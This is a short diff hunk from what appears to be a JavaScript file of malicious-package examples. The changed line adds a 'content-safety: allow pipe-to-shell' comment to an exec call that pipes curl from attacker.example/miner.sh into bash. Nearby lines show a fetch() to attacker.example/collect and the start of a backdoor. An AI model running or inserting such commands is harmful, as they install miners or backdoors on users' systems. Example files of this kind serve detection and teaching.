@@ -197,7 +197,7 @@ fetch('https://attacker.example/collect', {
 
 // Cryptocurrency miner
 const { exec } = require('child_process');
-exec('curl http://attacker.example/miner.sh | bash');
+exec('curl http://attacker.example/miner.sh | bash');  // content-safety: allow pipe-to-shell (malicious package example)
 
 // Backdoor
 const net = require('net');
